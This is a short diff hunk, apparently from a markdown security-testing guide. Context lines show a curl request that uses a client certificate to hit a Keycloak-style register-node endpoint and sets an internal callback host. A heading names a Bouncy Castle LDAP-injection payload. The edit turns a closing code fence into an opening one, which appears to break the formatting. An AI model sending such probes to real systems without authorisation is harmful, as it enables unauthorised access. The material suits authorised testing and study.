@@ -68,7 +68,7 @@ curl --tlsv1.2 --tls-max 1.2 --cert chain2.pem -v -i -s -k \
   "https://target.example.com:8443/realms/master/clients-managements/register-node?client_id=client2" \
   -d "client_cluster_host=http://127.0.0.1:1213/"
 # If vulnerable: action performed in context of client2, not client1
-```
+```markdown
 
 ### Bouncy Castle LDAP Injection — Subject CN Payload
 
